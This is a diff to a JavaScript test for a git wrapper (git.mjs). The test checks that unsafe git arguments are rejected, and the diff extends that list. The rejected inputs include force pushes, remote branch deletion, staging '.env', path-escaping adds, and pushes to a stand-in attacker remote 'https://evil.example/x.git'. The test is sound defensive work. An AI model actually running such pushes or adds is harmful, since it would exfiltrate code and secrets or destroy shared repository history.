@@ -54,6 +54,6 @@ test('git.mjs change commits, stashes, resets, restores and pushes, but never fo
   assert.equal(fs.readFileSync(path.join(root, 'app', 'a.txt'), 'utf8'), 'b\n');
   assert.equal(run('change', 'app', 'reset', '--hard', 'HEAD~1').status, 0);
   assert.equal(fs.readFileSync(path.join(root, 'app', 'a.txt'), 'utf8'), 'a\n');
-  for (const a of [['push', '--force'], ['push', '-f'], ['push', '-uf', 'origin'], ['push', 'origin', '+HEAD'], ['push', 'origin', ':dev'], ['push', '--delete', 'origin', 'dev'], ['add', '.env'], ['add', '-A'], ['add', '.'], ['add', '*.txt'], ['push', 'https://evil.example/x.git', 'HEAD'], ['push', '--repo=https://evil.example/x.git'], ['push', '--rep=x'], ['rebase', 'dev']])
+  for (const a of [['push', '--force'], ['push', '-f'], ['push', '-uf', 'origin'], ['push', 'origin', '+HEAD'], ['push', 'origin', ':dev'], ['push', '--delete', 'origin', 'dev'], ['add', '.env'], ['add', '-A'], ['add', '.'], ['add', '*.txt'], ['push', 'https://evil.example/x.git', 'HEAD'], ['push', '--repo=https://evil.example/x.git'], ['push', '--rep=x'], ['push', '--repo', 'https://evil.example/x.git', 'origin'], ['push', 'origin', 'https://evil.example/x.git'], ['add', ':/'], ['add', '../floorplan/git.mjs'], ['add', 'no-such-file'], ['look', 'app', 'diff', '--ou=x'], ['rebase', 'dev']])
     assert.equal(run('change', 'app', ...a).status, 2, a.join(' '));
 });
